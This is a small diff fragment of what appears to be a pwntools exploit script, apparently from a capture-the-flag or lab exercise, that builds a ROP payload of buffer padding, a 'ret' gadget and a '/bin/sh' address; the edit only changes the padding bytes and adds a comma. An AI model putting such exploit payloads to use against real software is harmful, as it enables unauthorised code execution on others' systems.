@@ -46,9 +46,9 @@ rop = ROP(exe)
 ret_gadget = rop.find_gadget(['ret'])[0]
 
 payload = flat(
-    b"I"*offset + b"I"*8,
+    b"A"*offset + b"A"*8,
     ret_gadget,
-    binsh
+    binsh,
 )
 
 
